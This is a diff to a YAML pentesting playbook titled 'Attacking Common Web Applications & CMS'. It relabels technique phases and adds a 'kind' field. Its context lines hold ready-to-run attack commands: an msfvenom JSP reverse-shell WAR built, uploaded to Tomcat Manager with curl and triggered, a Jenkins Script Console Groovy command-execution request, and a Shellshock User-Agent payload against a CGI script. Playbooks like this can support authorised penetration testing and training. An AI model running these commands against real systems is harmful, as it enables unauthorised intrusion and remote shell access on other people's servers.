@@ -1,5 +1,6 @@
 id: common-apps
 title: Attacking Common Web Applications & CMS
+kind: service
 category: web
 description: 'Methodology for attacking enterprise web applications and CMS platforms: WordPress, Tomcat Manager, Jenkins Script Console, Drupalgeddon, and CGI Shellshock.'
 triggers:
@@ -34,7 +35,7 @@ techniques:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/wordpress
   - id: apps-tomcat-war-upload
     title: Tomcat Manager Authenticated WAR File Upload
-    phase: exploitation
+    phase: foothold
     purpose: Deploy a malicious `.war` payload to Tomcat Manager GUI/API (`/manager/html` or `/manager/text`) to spawn a reverse shell.
     commands:
       - cmd: msfvenom -p java/jsp_shell_reverse_tcp LHOST={{LHOST|10.10.14.2}} LPORT=4444 -f war -o revshell.war && curl -u "{{USERNAME|tomcat}}:{{PASSWORD|s3cret}}" -T revshell.war "{{TARGET_URL}}/manager/text/deploy?path=/revshell&update=true" && curl -s "{{TARGET_URL}}/revshell/"
@@ -47,7 +48,7 @@ techniques:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/tomcat
   - id: apps-jenkins-groovy-rce
     title: Jenkins Script Console Groovy Command Execution
-    phase: exploitation
+    phase: foothold
     purpose: Execute arbitrary Java/Groovy code on the Jenkins controller or agents via the `/script` administrative console.
     commands:
       - cmd: curl -s -u "{{USERNAME|admin}}:{{PASSWORD|password}}" -d "script=println+'whoami'.execute().text" "{{TARGET_URL}}/scriptText"
@@ -61,7 +62,7 @@ techniques:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/jenkins
   - id: apps-shellshock-cgi
     title: CGI Shellshock Remote Code Execution (CVE-2014-6271)
-    phase: exploitation
+    phase: foothold
     purpose: Inject bash function definition payloads into HTTP User-Agent / Referer headers to execute commands via vulnerable CGI scripts.
     commands:
       - cmd: 'curl -H "User-Agent: () { :; }; echo; echo; /bin/bash -c ''id; whoami''" "{{TARGET_URL}}/cgi-bin/test.cgi"'
